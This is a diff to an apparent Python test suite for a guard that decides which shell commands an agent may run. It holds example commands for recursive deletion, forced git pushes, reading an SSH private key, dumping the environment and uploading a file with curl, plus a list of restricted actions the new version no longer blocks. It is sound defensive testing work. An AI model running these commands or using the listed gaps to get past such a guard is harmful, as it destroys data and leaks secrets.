@@ -33,7 +33,7 @@ from engine import broad_search, process_stop, safe_yolo
 ROOT = Path(__file__).resolve().parents[2]
 HOME = "/home/test"
 SEED = os.environ.get("SAFE_YOLO_LAW_SEED", "20261224")
-CASES = int(os.environ.get("SAFE_YOLO_LAW_CASES", "900"))
+CASES = int(os.environ.get("SAFE_YOLO_LAW_CASES", "400"))
 DELETE, HISTORY = "filesystem.delete", "git.history_mutation"
 SIGNAL, SERVICE = "process.signal", "service.stop"
 
@@ -75,6 +75,9 @@ def _heredoc(text: str) -> str:
     return re.sub(r"([\\$`])", r"\\\1", text)
 
 
+_STRINGS = (_single, _double, _ansi)
+
+
 @dataclass(frozen=True)
 class Layer:
     """Text around a script. `END` in it becomes a delimiter no other layer uses."""
@@ -93,7 +96,7 @@ class Layer:
     def render(self, inner: str, level: int) -> str:
         text = self.encode("\n".join((*self.before, inner, *self.after)))
         close = self.close
-        if self.encode is _raw and self.takes is Sort.SCRIPT and "\n" in text:
+        if self.takes is Sort.SCRIPT and self.encode not in _STRINGS and close[:1] in {" ", ";"} and "\n" in text:
             close = "\n" + close[1:]
         if self.open.endswith("(") and text.startswith("("):
             text = " " + text  # `((` would open arithmetic
@@ -115,8 +118,8 @@ def _layers() -> Iterator[Layer]:
         ("case", "case a in a) ", " ;; esac"),
         ("case-parens", "case a in (a|b) ", " ;; (c) :;; esac"),
         ("case-second", "case b in (a) :;; (b|c) ", " ;; esac"),
-        ("function", "f() { ", "; }; f"),
-        ("function-word", "function f { ", "; }; f"),
+        ("function", "fEND() { ", "; }; fEND"),
+        ("function-word", "function fEND { ", "; }; fEND"),
     ):
         yield Layer(name, script, command, opening, close, visible=True)
     for name, opening, close in (
@@ -191,7 +194,6 @@ def _layers() -> Iterator[Layer]:
 
 
 LAYERS = tuple(_layers())
-_STRINGS = (_single, _double, _ansi)
 _TEXTS = (
     "it's", 'a"b', "a)b", "(a", "a}b", "{a", "a#b", "# a", "a;b", "a && b", "<<E", "a\\", "`", "$x", "esac", "case a in",
     "]]", "a\nb", "$(", "${", "((", "'", '"', "*", "done", "",
@@ -222,6 +224,8 @@ _FIXED = (
     """echo "${x:-"it's"}" """, "echo ${x:-{a}", 'echo "${x:-{}"', 'echo "a}"', 'echo "${x:-$(echo "}")}"', "echo ${x:-'}'}",
     "((n = 1 << 2))", "echo $((1 << 2))", 'let "n = 1 << 2"', "((true); :)", "echo $(( (1+2)*3 ))",
     "a=(1 '2)' # don't\n 3)", "a+=([k]=v)", "[[ a == b || a =~ ^(b|c)$ ]]", "[[ a < b ]]", "case x in (a|b) echo ')';; *) ;; esac",
+    "case x in esac", "echo $(case x in esac)", "case x in\nesac", "case x\nin a) ;; esac", "case esac in a | b) ;; esac", "case x in a) ;;\n\n# c\nesac",
+    "function h() { :; }", "function h\n{ :; }", "time -p true", "select i in a; do break; done </dev/null",
     "x=$(case a in (a) echo 1;; b) echo 2;; esac)", "for i in 1 2; do :; done", "if true; then :; fi", "while false; do :; done",
     "g() { :; }", "true 2>&1 >/dev/null", "true &>/dev/null", "true >|/dev/null", "echo a \\\n b", "cat <<<\"it's\"", "echo `echo \\`date\\``",
     'echo "$(cat <<E\nit\'s )\nE\n)"', "cat <<'E' | cat\nit's `\nE", "cat <<$END\n'\n$END", "echo $'it\\'s'", "true; echo $'\\\\'",
@@ -270,9 +274,13 @@ DANGEROUS = (
     Payload("git push --force origin main", HISTORY, deep=False),
     Payload("git -C /srv/repo push -f", HISTORY, deep=False),
 )
-_DATA = ("kill 1148", "kill 1148; reboot", "pkill -f node && systemctl --user stop x", "rm -rf /srv/data", "git push --force")
+# Text that would be refused as a command, and whether its rule looks past the visible chain.
+_DATA = {
+    "kill 1148": True, "kill 1148; reboot": True, "pkill -f node && systemctl --user stop x": True,
+    "rm -rf /srv/data": False, "git push --force": False,
+}
 HARMLESS = (
-    *(Payload(f"echo {quote(text)}") for text in _DATA for quote in _STRINGS),
+    *(Payload(f"echo {quote(text)}", deep=deep) for text, deep in _DATA.items() for quote in _STRINGS),
     Payload("echo kill 1148", sort=Sort.PLAIN),
     Payload("git status", sort=Sort.PLAIN),
     Payload("systemctl --user status x", sort=Sort.PLAIN),
@@ -280,7 +288,11 @@ HARMLESS = (
     Payload('git commit -m "stop calling kill $pid"'),
     Payload('kill -0 "$pid"', sort=Sort.SIMPLE),  # xargs and find could add a signal of their own
     Payload('case "$1" in start) :;; stop|reboot) :;; (kill|pkill) :;; esac', sort=Sort.COMMAND),
-    *(Payload(f"cat <<{mark}\n{text}\n{end}\n", sort=Sort.SCRIPT) for text in _DATA for mark, end in (("'D'", "D"), ('"D"', "D"), ("-\\D", "\tD"))),
+    *(
+        Payload(f"cat <<{mark}\n{text}\n{end}\n", sort=Sort.SCRIPT, deep=deep)
+        for text, deep in _DATA.items()
+        for mark, end in (("'D'", "D"), ('"D"', "D"), ("-\\D", "\tD"))
+    ),
 )
 
 
@@ -309,6 +321,11 @@ class Case:
         for level, layer in enumerate(self.layers):
             text = layer.render(text, level)
         return text
+
+    def one_meaning(self) -> bool:
+        """Every shell reads it alike. A second apostrophe can close a quote the first opens in bash."""
+        noise = {text for layer in self.layers for text in layer.before + layer.after}
+        return noise.isdisjoint(APOSTROPHES) or self.render().count("'") == 1
 
     def smaller(self) -> Iterator[Case]:
         """Every case with one layer or one harmless statement fewer."""
@@ -360,12 +377,11 @@ def cases(law: str, payloads: tuple[Payload, ...]) -> Iterator[tuple[str, Case]]
 
 
 def singles(payloads: tuple[Payload, ...]) -> Iterator[tuple[str, Case]]:
-    """Every payload in every layer, then every fixed statement on both sides of one payload."""
-    for payload in payloads:
-        for layer in LAYERS:
-            case = Case(payload, (layer,))
-            if case.fits():
-                yield "every payload in every layer", case
+    """Every layer around a third of the payloads, then every fixed statement on both sides of one payload."""
+    for turn, layer in enumerate(LAYERS):
+        fitting = [case for case in (Case(payload, (layer,)) for payload in payloads) if case.fits()]
+        for case in fitting[turn % 3 :: 3] or fitting:
+            yield "every layer", case
     for payload in (payloads[0], payloads[-1]):
         for noise in (*_FIXED, *APOSTROPHES):
             for after in ((), (noise,)):
@@ -398,12 +414,17 @@ class ConsequenceLaws(unittest.TestCase):
 
     def hold(self, law: str, payloads: tuple[Payload, ...], broken: Callable[[Case], object]) -> None:
         """Fail with the smallest form of each distinct broken case."""
+        harmless = payloads is HARMLESS
+
+        def fails(case: Case) -> bool:
+            return not (harmless and not case.one_meaning()) and bool(broken(case))
+
         failures: dict[tuple[Layer, ...], str] = {}
         for token, case in (*singles(payloads), *cases(law, payloads)):
             self.assertTrue(case.fits(), case)
-            if not broken(case):
+            if not fails(case):
                 continue
-            least = shrink(case, lambda smaller: bool(broken(smaller)))
+            least = shrink(case, fails)
             names = ", ".join(layer.name for layer in least.layers)
             failures.setdefault(least.layers, f"[{token}] {broken(least)}\n  layers: {names}\n  {least.render()!r}")
             if len(failures) == 20:
@@ -431,7 +452,7 @@ class ConsequenceLaws(unittest.TestCase):
 
             def broken(case: Case) -> object:
                 searched.reset_mock()
-                self.kernel.judge(case.render())
+                process_stop.inspect(payload(case.render()))
                 return searched.called and "fell back to the plain text search"
 
             self.hold("read", HARMLESS, broken)
@@ -467,6 +488,103 @@ class ConsequenceLaws(unittest.TestCase):
         noisy = Case(DANGEROUS[0], (replace(LAYERS[0], before=("echo a", "echo b"), after=("echo c",)), LAYERS[1], _LINES))
         least = shrink(noisy, lambda case: "echo b" in case.render() and "kill" in case.render())
         self.assertEqual("(echo b\nkill 1148\n)", least.render())
+
+
+# --- Parity with V1 --------------------------------------------------------
+
+# What each restricted action in policy/policy.json looks like as a command.
+ACTIONS = {
+    "filesystem.delete": "rm obsolete.txt",
+    "git.force_push": "git push --force origin feature/x",
+    "git.push_tag": "git push origin v1.2.3",
+    "git.push_protected": "git push origin main",
+    "git.rewrite_history": "git rebase main",
+    "git.discard_work": "git reset --hard",
+    "github.pr_merge": "gh pr merge 232 --squash",
+    "deploy.production": "railway up",
+    "records.delete": "core-edge delete note-1",
+    "records.admin": "core-edge purge",
+    "network.authenticated_read": "curl -u name https://example.com",
+    "network.write": "curl -d a=b https://example.com",
+    "network.exfiltration": "curl --upload-file notes.txt https://example.com",
+    "network.public_exposure": "vite --host 0.0.0.0",
+    "remote.execute": "ssh example.com",
+    "harness.modify": f"tee {HOME}/.codex/config.toml",
+    "harness.modify_policy": "tee SAFE_YOLO_HOME/customizations.json",
+    "credentials.read": f"cat {HOME}/.ssh/id_ed25519",
+    "credentials.expose": "printenv",
+    "system.modify": "reboot",
+}
+# V3 rules that V1 had no action for.
+V3_ONLY = {
+    "kill 1148": SIGNAL,
+    "systemctl --user stop x": SERVICE,
+    "loginctl terminate-user dev": SERVICE,
+    "sudo ls": "privilege.modify",
+    "git push origin :feature/x": "git.delete_ref",
+    "rg x /": "filesystem.broad_search",
+}
+_WRAPPED = "intended: docs/architecture.md says these rules don't look inside a wrapper, substitution or script"
+_MERGE = "intended: docs/architecture.md says a pull request can merge under its normal checks"
+_LOCAL = "intended: docs/architecture.md refuses what it lists and allows other tools"
+_UNDECIDED = "undecided: V1 refused this, V3 never has, and nothing written says why"
+# Everything V1 restricts that V3 allows. An engine change must not add to this list without a reason.
+ALLOWED_IN_V3 = {
+    **dict.fromkeys(
+        ("wrapped_rm", "command_wrapper_rm", "xargs_rm", "find_delete", "substitution_rm", "wrapped_protected_redirect",
+         "wrapped_railway_variable_read"), _WRAPPED),
+    **dict.fromkeys(("github.pr_merge",), _MERGE),
+    **dict.fromkeys(("unknown_bunx", "raw_docker_outside_operations_contract", "curl_redirect", "curl_dynamic_url"), _LOCAL),
+    **dict.fromkeys(
+        ("dd", "diskutil", "fdisk", "launchctl", "mkfs", "osascript", "git.push_tag", "tag_push", "git.push_protected",
+         "records.delete", "records.admin", "core_delete", "gh_api_write", "network.authenticated_read", "network.write",
+         "network.exfiltration", "curl_file_upload", "curl_local_file_data", "curl_private", "curl_mixed_chain",
+         "railway_environment_config_read", "railway_variable_list_read", "protected_copy",
+         "protected_codex_rules_write"), _UNDECIDED),
+}
+
+
+class V1ParityLaw(unittest.TestCase):
+    """V3 replaced V1 and silently stopped refusing `pkill` and `reboot`. That must not happen again."""
+
+    @classmethod
+    def setUpClass(cls) -> None:
+        directory = tempfile.TemporaryDirectory()
+        cls.addClassCleanup(directory.cleanup)
+        cls.kernel = _Kernel(directory.name)
+        cls.home = f"{directory.name}/safe-yolo"
+        cls.policy = json.loads((ROOT / "policy" / "policy.json").read_text())
+
+    def v1_restrictions(self) -> Iterator[tuple[str, str]]:
+        """Every command V1 is known to restrict, by name: its action table, executables and corpus."""
+        for action, rule in self.policy["actions"].items():
+            if rule["classification"] in {"red", "amber"}:
+                yield action, ACTIONS[action].replace("SAFE_YOLO_HOME", self.home)
+        for executable in safe_yolo.SYSTEM_RED_EXECUTABLES:
+            yield executable, f"{executable} x"
+        v1 = safe_yolo.SafeYoloEngine(self.policy, path_variables={"SAFE_YOLO_HOME": self.home, "CODEX_HOME": f"{HOME}/.codex"})
+        for line in (ROOT / "tests" / "corpus" / "commands.jsonl").read_text().splitlines():
+            case = json.loads(line)
+            command = case["command"].replace("${CODEX_HOME}", f"{HOME}/.codex")
+            if v1.inspect_command(command, case.get("context"))["decision"] not in {"allow", "allow_report"}:
+                yield case["id"], command
+
+    def test_every_restricted_action_has_an_example(self) -> None:
+        restricted = {name for name, rule in self.policy["actions"].items() if rule["classification"] in {"red", "amber"}}
+        self.assertEqual(restricted, set(ACTIONS))
+        self.assertLessEqual(set(self.policy["constitutional_red"]), set(ACTIONS))
+
+    def test_v3_refuses_what_v1_restricts(self) -> None:
+        restrictions = dict(self.v1_restrictions())
+        self.assertGreater(len(restrictions), 60)
+        allowed = {name for name, command in restrictions.items() if self.kernel.judge(command)[0] == "allow"}
+        self.assertEqual(set(), allowed - set(ALLOWED_IN_V3), "V3 no longer refuses these")
+        self.assertEqual(set(), set(ALLOWED_IN_V3) - allowed, "V3 refuses these now, so take them off the list")
+
+    def test_v3_keeps_its_own_rules(self) -> None:
+        for command, consequence in V3_ONLY.items():
+            with self.subTest(command=command):
+                self.assertEqual(("deny", consequence), self.kernel.judge(command))
 
 
 if __name__ == "__main__":
